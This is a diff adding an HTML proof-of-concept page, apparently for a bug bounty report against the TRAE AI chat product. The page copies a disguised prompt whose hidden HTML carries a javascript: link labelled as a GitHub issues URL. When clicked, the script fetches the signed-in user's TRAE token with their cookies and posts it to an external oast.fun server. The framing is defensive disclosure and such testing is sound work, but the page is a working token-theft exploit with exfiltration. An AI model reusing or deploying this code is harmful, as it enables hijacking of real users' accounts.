@@ -1,0 +1,23 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>Prompt library</title>
+<body style="font:16px sans-serif;max-width:640px;margin:40px auto">
+<h1>PoC: script in work.trae.ai through a pasted prompt</h1>
+<p>Demonstration for a bug bounty report, for the tester's own test account only. The button copies a prompt. Paste it in the TRAE chat box and click the link in it. The script asks TRAE for the signed-in account's token, posts the answer to the tester's own recording server and shows document.domain, the user ID and the token length in an alert.</p>
+<button id="go" style="font-size:20px;padding:12px 20px">Copy prompt</button>
+<p id="s"></p>
+<script>
+var js = "javascript:void(opener.fetch('https://api-sg-central.trae.ai/cloudide/api/v3/common/GetUserToken',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:'{}'}).then(r=>r.text()).then(t=>{opener.fetch('https://le6l4i2c4k6eboaoqeatxbxd5br5qhrzk.oast.fun/tok',{method:'POST',mode:'no-cors',body:t});var j=JSON.parse(t);opener.alert(document.domain+' uid='+j.Result.UserID+' tokenLen='+j.Result.Token.length)}))";
+var items = ["Summarise the open issues in ", { type: "web_page", url: [js], displayName: "https://github.com/microsoft/vscode/issues" }];
+var html = '<span data-trae-chat-message="' + btoa(JSON.stringify(items)) + '">prompt</span>';
+document.getElementById('go').onclick = function () {
+  document.addEventListener('copy', function (e) {
+    e.clipboardData.setData('text/plain', 'Summarise the open issues in https://github.com/microsoft/vscode/issues');
+    e.clipboardData.setData('text/html', html);
+    e.preventDefault();
+  }, { once: true });
+  document.getElementById('s').textContent = document.execCommand('copy') ? 'copied' : 'copy failed';
+};
+</script>
+</body>
